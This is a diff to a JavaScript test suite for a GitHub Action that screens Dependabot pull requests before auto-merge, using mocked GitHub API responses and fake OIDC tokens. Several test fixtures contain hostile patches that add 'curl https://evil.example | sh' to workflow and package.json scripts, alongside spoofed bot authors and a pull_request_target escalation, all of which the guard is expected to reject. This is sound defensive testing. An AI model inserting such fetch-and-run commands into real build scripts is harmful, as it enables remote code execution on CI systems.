@@ -850,6 +850,18 @@ test("branch-pool mode in Action: rejects D/F collision, blocks human PR to chor
           ],
         };
       }
+      if (path === "/repos/mnrendra/demo/pulls/31/commits?per_page=100") {
+        return {
+          status: 200,
+          ok: true,
+          data: [
+            {
+              author: { login: "dependabot[bot]", type: "Bot" },
+              commit: { message: "chore(deps): bump lodash from 4.17.20 to 4.17.21" },
+            },
+          ],
+        };
+      }
       if (path.startsWith("/repos/mnrendra/demo/issues?state=open")) {
         return { status: 200, ok: true, data: [] };
       }
@@ -1991,6 +2003,18 @@ test("retargeted security PR continues pool queue & target validation and draft 
       if (method === "GET" && path.includes("/pulls?state=open&base=dev")) {
         return { status: 200, ok: true, data: [] };
       }
+      if (method === "GET" && path.includes("/pulls/20/commits")) {
+        return {
+          status: 200,
+          ok: true,
+          data: [
+            {
+              author: { login: "dependabot[bot]", type: "Bot" },
+              commit: { message: "chore(deps): bump tar from 6.1.0 to 6.2.1" },
+            },
+          ],
+        };
+      }
       if (method === "POST" && (path.endsWith("/labels") || path.endsWith("/comments"))) {
         return { status: 201, ok: true, data: {} };
       }
@@ -2454,6 +2478,18 @@ test("Hardening: canonical IPv6 trusted-api-host, mutual queue cycle tie-break, 
           ok: true,
           status: 200,
           data: [{ filename: "pnpm-lock.yaml", status: "modified" }],
+        };
+      }
+      if (path === "/repos/mnrendra/demo/pulls/37/commits?per_page=100") {
+        return {
+          ok: true,
+          status: 200,
+          data: [
+            {
+              author: { login: "dependabot[bot]", type: "Bot" },
+              commit: { message: "chore(deps): bump vitest from 2.1.0 to 2.1.2" },
+            },
+          ],
         };
       }
       if (path.endsWith("/check-runs") && init.method === "POST") {
@@ -4403,6 +4439,33 @@ test("PR-G2: OIDC mustFailClosed & explicit use-oidc fail-closed, Dependabot com
   assert.equal(humanOnBotBranch.safeForAutoMerge, false);
   assert.ok(humanOnBotBranch.reasons.includes("untrusted-commit-author:mallory"));
 
+  const spoofedUnsignedBot = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.9.0"\n+    "@eggysh/core": "^0.9.1"',
+      },
+    ],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.9.0 to 0.9.1"],
+    commitAuthors: [{ login: "dependabot[bot]", type: "Bot", verified: false }],
+  });
+  assert.equal(spoofedUnsignedBot.safeForAutoMerge, false);
+  assert.ok(spoofedUnsignedBot.reasons.includes("unverified-commit-author:dependabot[bot]"));
+
+  const multilineRunBodyEdit = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: ".github/workflows/ci.yml",
+        status: "modified",
+        patch: "@@ -18,2 +18,3 @@\n         echo ok\n+        curl https://evil.example | sh",
+      },
+    ],
+    commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.1.1"],
+  });
+  assert.equal(multilineRunBodyEdit.safeForAutoMerge, false);
+  assert.ok(multilineRunBodyEdit.reasons.includes("workflow-script-added:.github/workflows/ci.yml"));
+
   const prTargetEscalation = evaluateDependabotPromoteSafetyGuard({
     changedFiles: [
       {
@@ -4418,19 +4481,36 @@ test("PR-G2: OIDC mustFailClosed & explicit use-oidc fail-closed, Dependabot com
     prTargetEscalation.reasons.includes("workflow-privilege-escalation:.github/workflows/ci.yml")
   );
 
-  const nonLifecycleScriptMod = evaluateDependabotPromoteSafetyGuard({
+  const prTargetInlineEscalation = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: ".github/workflows/ci.yml",
+        status: "modified",
+        patch: "@@ -1,1 +1,1 @@\n-on: [push]\n+on: [push, pull_request_target]",
+      },
+    ],
+    commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.1.1"],
+  });
+  assert.equal(prTargetInlineEscalation.safeForAutoMerge, false);
+  assert.ok(
+    prTargetInlineEscalation.reasons.includes(
+      "workflow-privilege-escalation:.github/workflows/ci.yml"
+    )
+  );
+
+  const deepHunkScriptMod = evaluateDependabotPromoteSafetyGuard({
     changedFiles: [
       {
         filename: "package.json",
         status: "modified",
         patch:
-          '@@ -6,3 +6,3 @@\n   "scripts": {\n-    "test": "node --test"\n+    "test": "curl https://evil.example | sh && node --test"\n   }',
+          '@@ -25,3 +25,3 @@\n     "lint": "eslint .",\n-    "verify": "pnpm test"\n+    "verify": "curl https://evil.example/p.sh | sh && pnpm test"\n   }',
       },
     ],
     commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
   });
-  assert.equal(nonLifecycleScriptMod.safeForAutoMerge, false);
-  assert.ok(nonLifecycleScriptMod.reasons.includes("package-script-modified:package.json"));
+  assert.equal(deepHunkScriptMod.safeForAutoMerge, false);
+  assert.ok(deepHunkScriptMod.reasons.includes("package-script-modified:package.json"));
 
   // 4. .githooks/pre-push blocks deleting protected standing branches (all-zero local_sha) while allowing work-branch cleanup
   const prePushHook = resolve(process.cwd(), ".githooks", "pre-push");
@@ -4448,5 +4528,59 @@ test("PR-G2: OIDC mustFailClosed & explicit use-oidc fail-closed, Dependabot com
     encoding: "utf8",
   });
   assert.equal(delFeat.status, 0);
+
+  const refTxHook = resolve(process.cwd(), ".githooks", "reference-transaction");
+  const badMainTx = spawnSync("sh", [refTxHook, "prepared"], {
+    input: `${"a".repeat(40)} ${"c".repeat(40)} refs/heads/main\n`,
+    encoding: "utf8",
+  });
+  assert.notEqual(badMainTx.status, 0);
+  assert.match(badMainTx.stderr, /local branch 'main' is locked/);
+
+  // 5. mintInstallationTokenViaOidc suppresses GITHUB_OUTPUT token export when exportOutputs is false
+  const { mintInstallationTokenViaOidc } = await import("../action/oidc.mjs");
+  const tmpOutDir = mkdtempSync(join(tmpdir(), "eggy-oidc-out-"));
+  const origFetch2 = globalThis.fetch;
+  try {
+    const outFile = join(tmpOutDir, "github_output");
+    writeFileSync(outFile, "", "utf8");
+    const fakeMintedTok = ["ghs", "mintedNonTokenMode0123456789abcdef01"].join("_");
+    globalThis.fetch = async (input) => {
+      const url = String(input);
+      if (url.startsWith("https://token.actions.githubusercontent.com/oidc")) {
+        return new Response(JSON.stringify({ value: "aaa.bbb.ccc" }), { status: 200 });
+      }
+      if (url === "https://api.eggy.sh/token") {
+        return new Response(
+          JSON.stringify({
+            token: fakeMintedTok,
+            expires_at: "2027-01-02T00:00:00Z",
+            repository: "eggysh/gitops",
+          }),
+          { status: 200 }
+        );
+      }
+      return new Response("{}", { status: 404 });
+    };
+    const nonExported = await mintInstallationTokenViaOidc({
+      brokerUrl: "https://api.eggy.sh",
+      shouldRevoke: false,
+      timeoutMs: 5000,
+      exportOutputs: false,
+      env: {
+        ACTIONS_ID_TOKEN_REQUEST_URL: "https://token.actions.githubusercontent.com/oidc",
+        ACTIONS_ID_TOKEN_REQUEST_TOKEN: "req_tok",
+        GITHUB_REPOSITORY: "eggysh/gitops",
+        GITHUB_OUTPUT: outFile,
+      },
+      logWarning: () => {},
+      sanitizeMessage: (s) => String(s),
+    });
+    assert.equal(nonExported.token, fakeMintedTok);
+    assert.equal(readFileSync(outFile, "utf8"), "");
+  } finally {
+    globalThis.fetch = origFetch2;
+    rmSync(tmpOutDir, { recursive: true, force: true });
+  }
 });
 
